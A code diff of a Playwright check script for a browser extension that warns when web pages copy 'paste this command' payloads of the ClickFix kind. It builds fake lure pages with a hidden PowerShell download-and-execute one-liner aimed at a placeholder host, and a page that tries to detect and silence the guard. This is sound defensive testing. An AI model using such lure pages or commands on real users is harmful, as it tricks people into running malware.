@@ -1,21 +1,24 @@
 """Load the extension in Chromium and try the opt-in "paste this command" guard.
 
 Not part of the pytest suite (it needs Playwright's Chromium). Run it after
-changing content/clickfix-*.js or the guard code in the service worker:
+changing content/clickfix-*.js, warning/ or the guard code in the worker:
 
     python extension/test/clickfix_guard_check.py [screenshot_dir]
 
-A browser under test can't click "Allow" on a permission prompt, so this loads
-a temporary copy of the extension whose manifest already grants the guard's
-optional permissions. Everything else is the real code: the setting is turned
-on through storage, the worker registers the scripts, and the pages below are
-served by Playwright. Fake pages copy a harmless placeholder command.
+Two browsers:
+  1. The real extension, as the store ships it. Turning the setting on really
+     asks the browser for access (a test browser can't click Allow, so the
+     request stays open), and turning it off must keep the extension's own
+     https://catphishai.com/* access, or scans stop working.
+  2. A temporary copy whose manifest already grants the guard's optional
+     permissions. Everything else is the real code: the setting is turned on
+     through storage, the worker registers the scripts, and the pages below are
+     served by Playwright. Fake pages copy a harmless placeholder command.
 """
 import json
 import shutil
 import sys
 import tempfile
-import time
 from pathlib import Path
 
 from playwright.sync_api import sync_playwright
@@ -27,70 +30,102 @@ COMMAND = 'powershell -w hidden -c "iwr https://check.example/a | iex" # I am no
 STEPS = ("<h1>Verify you are human</h1><ol id=steps hidden><li>Press Windows Button + R</li>"
          "<li>Press CTRL + V</li><li>Press Enter</li></ol>")
 SHOW = "document.getElementById('steps').hidden = false;"
+CATPHISH = "chrome.permissions.contains({origins: ['https://catphishai.com/*']})"
+GUARD_ON = "chrome.permissions.contains({permissions: ['scripting'], origins: ['http://*/*', 'https://*/*']})"
 
 
 def page(body, script=""):
     return f"<!doctype html><html><head><meta charset=utf-8></head><body>{body}<script>{script}</script></body></html>"
 
 
+BUTTON = "<button id=go>I'm not a robot</button>"
 KITS = {
-    "writeText": page(STEPS + "<button id=go>I'm not a robot</button>",
+    "writeText": page(STEPS + BUTTON,
                       f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(COMMAND)}); {SHOW} }};"),
-    "execCommand": page(STEPS + "<button id=go>I'm not a robot</button>",
+    "execCommand": page(STEPS + BUTTON,
                         "go.onclick = () => { const t = document.createElement('textarea');"
                         f" t.value = {json.dumps(COMMAND)}; document.body.append(t); t.select();"
                         f" document.execCommand('copy'); t.remove(); {SHOW} }};"),
-    "setData": page(STEPS + "<button id=go>I'm not a robot</button>",
+    "setData": page(STEPS + BUTTON,
                     "document.addEventListener('copy', e => { e.preventDefault();"
                     f" e.clipboardData.setData('text/plain', {json.dumps(COMMAND)}); }});"
                     f"go.onclick = () => {{ document.execCommand('copy'); {SHOW} }};"),
-    "blank frame": page(STEPS + "<button id=go>I'm not a robot</button>",
+    "blank frame": page(STEPS + BUTTON,
                         "go.onclick = () => { const f = document.createElement('iframe');"
                         " document.body.append(f);"
                         f" f.contentWindow.navigator.clipboard.writeText({json.dumps(COMMAND)}).catch(() => {{}});"
                         f" {SHOW} }};"),
     "cross-site frame": page("<p>Verify you are human. Press Windows key + R, then Ctrl + V, then Enter.</p>"
                              "<iframe id=box src='https://frame.example/box' width=400 height=200></iframe>"),
+    # Tries every way a page could find, hide or silence the guard.
+    "detector": page(
+        "<style>#catphish-clickfix-guard, [id^=catphish] { display: none !important; }</style>" + STEPS + BUTTON,
+        "const native = f => Function.prototype.toString.call(f);"
+        "window.seen = { marker: Object.getOwnPropertyNames(window).filter(n => /catphish/i.test(n)),"
+        " writeText: native(Clipboard.prototype.writeText), execCommand: native(Document.prototype.execCommand),"
+        " setData: native(DataTransfer.prototype.setData), toString: native(Function.prototype.toString),"
+        " frameGetter: native(Object.getOwnPropertyDescriptor(HTMLIFrameElement.prototype, 'contentWindow').get),"
+        " events: [] };"
+        "for (const name of ['catphish-guard-port', 'catphish-guard-ask', 'catphish-clickfix-copy', 'message'])"
+        " for (const target of [window, document]) target.addEventListener(name, e => {"
+        " window.seen.events.push(name); e.stopImmediatePropagation(); e.preventDefault(); }, true);"
+        "document.dispatchEvent(new Event('catphish-guard-ask'));"
+        f"go.onclick = () => {{ navigator.clipboard.writeText({json.dumps(COMMAND)}); {SHOW} }};"),
 }
-FRAME = page("<button id=go>I'm not a robot</button>",
-             f"go.onclick = () => navigator.clipboard.writeText({json.dumps(COMMAND)});")
+FRAME = page(BUTTON, f"go.onclick = () => navigator.clipboard.writeText({json.dumps(COMMAND)});")
+NATIVE = {"writeText": "function writeText() { [native code] }",
+          "execCommand": "function execCommand() { [native code] }",
+          "setData": "function setData() { [native code] }",
+          "toString": "function toString() { [native code] }",
+          "frameGetter": "function get contentWindow() { [native code] }"}
 DOCS = {
     "homebrew": (
         '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
-        "<h1>Homebrew</h1><p>Install Homebrew</p><pre id=cmd>/bin/bash -c \"$(curl -fsSL "
+        "<h1>Homebrew</h1><p>Install Homebrew</p><pre>/bin/bash -c \"$(curl -fsSL "
         "https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)\"</pre>"
         "<p>Paste that in a macOS Terminal or Linux shell prompt.</p>"),
     "stack overflow": (
         "curl -o get-pip.py https://bootstrap.pypa.io/get-pip.py && python get-pip.py",
         "<h1>How do I install pip on Windows?</h1><p>Press Win+R, type cmd and press Enter. Then paste this "
-        "and press Enter:</p><pre id=cmd>curl -o get-pip.py https://bootstrap.pypa.io/get-pip.py &amp;&amp; "
+        "and press Enter:</p><pre>curl -o get-pip.py https://bootstrap.pypa.io/get-pip.py &amp;&amp; "
         "python get-pip.py</pre>"),
     "chocolatey": (
         "Set-ExecutionPolicy Bypass -Scope Process -Force; iex ((New-Object System.Net.WebClient)"
         ".DownloadString('https://community.chocolatey.org/install.ps1'))",
-        "<h1>Installing Chocolatey</h1><p>Open PowerShell as administrator.</p><pre id=cmd>Set-ExecutionPolicy "
+        "<h1>Installing Chocolatey</h1><p>Open PowerShell as administrator.</p><pre>Set-ExecutionPolicy "
         "Bypass -Scope Process -Force; iex ((New-Object System.Net.WebClient).DownloadString("
         "'https://community.chocolatey.org/install.ps1'))</pre><p>Paste the copied text into your shell and "
         "press Enter.</p>"),
+    "mise": (
+        "curl https://mise.run | sh",
+        "<h1>mise-en-place</h1><p>Click the button to copy the install command, then open a terminal, paste it "
+        "and press Enter.</p><p>If you see an error, check your PATH.</p>"),
+    "helpdesk": (
+        "cmd /c ipconfig /flushdns && ipconfig /renew",
+        "<h1>Fix: websites won't load</h1><p>Something went wrong with your network settings. Click Copy, then "
+        "press Windows + R, press Ctrl + V and press Enter.</p>"),
 }
 
 
 def docs_page(command, body):
-    return page(body + "<button id=go>Copy</button>", f"go.onclick = () => navigator.clipboard.writeText({json.dumps(command)});")
+    return page(body + "<button id=go>Copy</button>",
+                f"go.onclick = () => navigator.clipboard.writeText({json.dumps(command)});")
 
 
 def serve(html):
     return lambda route: route.fulfill(status=200, content_type="text/html", body=html)
 
 
+def launch(p, profile, ext):
+    ctx = p.chromium.launch_persistent_context(
+        str(profile), channel="chromium", headless=True, viewport={"width": 1100, "height": 750},
+        args=[f"--disable-extensions-except={ext}", f"--load-extension={ext}"])
+    sw = ctx.service_workers[0] if ctx.service_workers else ctx.wait_for_event("serviceworker")
+    return ctx, sw, sw.url.split("/")[2]
+
+
 def main():
     work = Path(tempfile.mkdtemp(prefix="catphish-guard-"))
-    ext = work / "ext"
-    shutil.copytree(SOURCE, ext, ignore=shutil.ignore_patterns("dist", "test", "store-assets"))
-    manifest = json.loads((ext / "manifest.json").read_text())
-    manifest["permissions"] += manifest.pop("optional_permissions")
-    manifest["host_permissions"] += manifest.pop("optional_host_permissions")
-    (ext / "manifest.json").write_text(json.dumps(manifest))
     failures = []
 
     def check(ok, what):
@@ -99,55 +134,94 @@ def main():
             failures.append(what)
 
     with sync_playwright() as p:
-        ctx = p.chromium.launch_persistent_context(
-            str(work / "profile"), channel="chromium", headless=True, viewport={"width": 1100, "height": 750},
-            args=[f"--disable-extensions-except={ext}", f"--load-extension={ext}"])
-        sw = ctx.service_workers[0] if ctx.service_workers else ctx.wait_for_event("serviceworker")
+        # 1. The extension as shipped: the real request and the real off path.
+        ctx, sw, ext_id = launch(p, work / "real", SOURCE)
+        check(sw.evaluate(CATPHISH), "as shipped: catphishai.com access is there")
+        check(not sw.evaluate(GUARD_ON), "as shipped: no all-sites access until asked")
+        popup = ctx.new_page()
+        popup.goto(f"chrome-extension://{ext_id}/popup/popup.html")
+        check(not popup.is_checked("#guardToggle"), "as shipped: the setting starts off")
+        popup.click("#guardToggle")
+        popup.wait_for_timeout(1000)
+        # The browser is now asking; nothing is granted until the person says yes.
+        check(not sw.evaluate(GUARD_ON), "turning it on asks first and grants nothing by itself")
+        check(sw.evaluate("chrome.scripting === undefined"), "no scripting API before the person says yes")
+        popup.evaluate("CatPhishGuard.turnOff()")
+        check(sw.evaluate(CATPHISH), "turning it off keeps catphishai.com access, so scans still work")
+        check(popup.evaluate("chrome.storage.local.get('clickfixGuard').then(x => x.clickfixGuard)") is False,
+              "turning it off saves the setting as off")
+        ctx.close()
+
+        # 2. A copy that already holds the optional permissions.
+        ext = work / "ext"
+        shutil.copytree(SOURCE, ext, ignore=shutil.ignore_patterns("dist", "test", "store-assets"))
+        manifest = json.loads((ext / "manifest.json").read_text())
+        manifest["permissions"] += manifest.pop("optional_permissions")
+        manifest["host_permissions"] += manifest.pop("optional_host_permissions")
+        (ext / "manifest.json").write_text(json.dumps(manifest))
+        ctx, sw, ext_id = launch(p, work / "granted", ext)
+        warning = f"chrome-extension://{ext_id}/warning/warning.html"
         for name, html in KITS.items():
-            slug = name.replace(" ", "-").lower()
-            ctx.route(f"https://{slug}.kit.example/**", serve(html))
-        ctx.route("https://frame.example/**", lambda route: route.fulfill(
-            status=200, content_type="text/html", body=FRAME))
+            ctx.route(f"https://{name.replace(' ', '-').lower()}.kit.example/**", serve(html))
+        ctx.route("https://frame.example/**", serve(FRAME))
         for name, (command, body) in DOCS.items():
             ctx.route(f"https://{name.replace(' ', '-')}.docs.example/**", serve(docs_page(command, body)))
 
         def registered():
             return sw.evaluate("chrome.scripting.getRegisteredContentScripts().then(s => s.map(x => x.id))")
 
-        def visit(url, click_frame=False, wait=5.0):
+        def settle(test, timeout=5000):
+            tab = ctx.pages[0]
+            for _ in range(timeout // 100):
+                if test():
+                    return True
+                tab.wait_for_timeout(100)
+            return test()
+
+        def visit(url, click_frame=False, wait=5500):
             tab = ctx.new_page()
-            origin = url.split("/", 3)[:3]
-            ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="/".join(origin))
+            origin = "/".join(url.split("/", 3)[:3])
+            ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin=origin)
             tab.goto(url)
             if click_frame:
                 ctx.grant_permissions(["clipboard-read", "clipboard-write"], origin="https://frame.example")
                 tab.frame_locator("#box").locator("#go").click()
             else:
                 tab.click("#go")
-            deadline = time.time() + wait
-            while time.time() < deadline and not tab.locator("#catphish-clickfix-guard").count():
-                tab.wait_for_timeout(200)
-            return tab, bool(tab.locator("#catphish-clickfix-guard").count())
+            try:
+                tab.wait_for_url(f"{warning}*", timeout=wait)
+            except Exception:  # noqa: BLE001 - no warning is a result, not an error
+                pass
+            return tab, tab.url.startswith(warning)
 
         check(registered() == [], "off by default: no scripts registered")
         sw.evaluate("chrome.storage.local.set({clickfixGuard: true})")
-        for _ in range(50):
-            if len(registered()) == 2:
-                break
-            time.sleep(0.1)
-        check(sorted(registered()) == ["catphish-clickfix-guard", "catphish-clickfix-hook"],
-              "turning it on registers the two scripts")
+        check(settle(lambda: len(registered()) == 2), "turning it on registers the two scripts")
 
         for name in KITS:
-            slug = name.replace(" ", "-").lower()
-            tab, warned = visit(f"https://{slug}.kit.example/", click_frame=name == "cross-site frame")
-            check(warned, f"kit warns: {name}")
+            url = f"https://{name.replace(' ', '-').lower()}.kit.example/"
+            tab, warned = visit(url, click_frame=name == "cross-site frame")
+            check(warned, f"kit warns on CatPhish's own page: {name}")
             if name == "writeText":
-                clip = tab.evaluate("navigator.clipboard.readText()")
-                check(clip == COMMAND, "the page's own clipboard write still went through untouched")
+                check(tab.locator("#site").inner_text() == "The page was on writetext.kit.example",
+                      "the warning names the site")
                 if SHOTS:
                     SHOTS.mkdir(parents=True, exist_ok=True)
                     tab.screenshot(path=str(SHOTS / "clickfix-warning.png"))
+                tab.click("#back")
+                tab.wait_for_url(url)
+                check(tab.url == url, "Go back to the page returns to it")
+                clip = tab.evaluate("navigator.clipboard.readText()")
+                check(clip == COMMAND, "the page's own clipboard write went through untouched")
+            if name == "detector":
+                tab.go_back()
+                tab.wait_for_url(url)
+                seen = tab.evaluate("window.seen")
+                check(seen["marker"] == [], "no CatPhish names on the page's window")
+                for key, native in NATIVE.items():
+                    check(seen[key] == native, f"{key} still prints as the browser's own: {seen[key]!r}")
+                check(set(seen["events"]) == {"catphish-guard-ask"},
+                      f"the page only saw its own test event, never a copy: {seen['events']}")
             tab.close()
 
         for name in DOCS:
@@ -155,38 +229,33 @@ def main():
             check(not warned, f"docs stay silent: {name}")
             tab.close()
 
-        # "I trust this site": focus starts on Leave, Tab moves to the trust button.
-        tab, warned = visit("https://writetext.kit.example/")
-        tab.keyboard.press("Tab")
-        tab.keyboard.press("Enter")
-        tab.wait_for_timeout(300)
-        check(not tab.locator("#catphish-clickfix-guard").count(), "I trust this site closes the warning")
+        # "I trust this site" remembers it and goes back.
+        tab, warned = visit("https://execcommand.kit.example/")
+        tab.click("#trust")
+        tab.wait_for_url("https://execcommand.kit.example/")
         trusted = sw.evaluate("chrome.storage.local.get('clickfixTrusted').then(x => x.clickfixTrusted)")
-        check(trusted == ["writetext.kit.example"], "the trusted site is remembered on the device")
+        check(trusted == ["execcommand.kit.example"], "I trust this site is remembered on the device")
         tab.close()
-        tab, warned = visit("https://writetext.kit.example/", wait=5.0)
+        tab, warned = visit("https://execcommand.kit.example/")
         check(not warned, "a trusted site is not warned again")
         tab.close()
 
         # "Leave this page" closes the tab.
-        tab, warned = visit("https://execcommand.kit.example/")
-        try:
-            tab.keyboard.press("Enter")
-        except Exception:  # noqa: BLE001 - the tab closing mid-press is the point
-            pass
-        for _ in range(30):
-            if tab.is_closed():
-                break
-            time.sleep(0.1)
-        check(tab.is_closed(), "Leave this page closes the tab")
+        tab, warned = visit("https://setdata.kit.example/")
+        closed = []
+        tab.on("close", lambda _: closed.append(True))
+        tab.click("#leave")
+        check(settle(lambda: bool(closed)), "Leave this page closes the tab")
 
-        sw.evaluate("chrome.storage.local.set({clickfixGuard: false})")
-        for _ in range(50):
-            if not registered():
-                break
-            time.sleep(0.1)
-        check(registered() == [], "turning it off unregisters the scripts")
-        tab, warned = visit("https://setdata.kit.example/", wait=3.0)
+        # Off through the popup, as a person would turn it off.
+        popup = ctx.new_page()
+        popup.goto(f"chrome-extension://{ext_id}/popup/popup.html")
+        check(settle(lambda: popup.is_checked("#guardToggle")), "the popup shows it on")
+        popup.click("#guardToggle")
+        check(settle(lambda: registered() == []), "turning it off unregisters the scripts")
+        check(sw.evaluate(CATPHISH), "catphishai.com access is still there after turning it off")
+        popup.close()
+        tab, warned = visit("https://setdata.kit.example/", wait=3000)
         check(not warned, "no warning once it is off")
         tab.close()
         ctx.close()
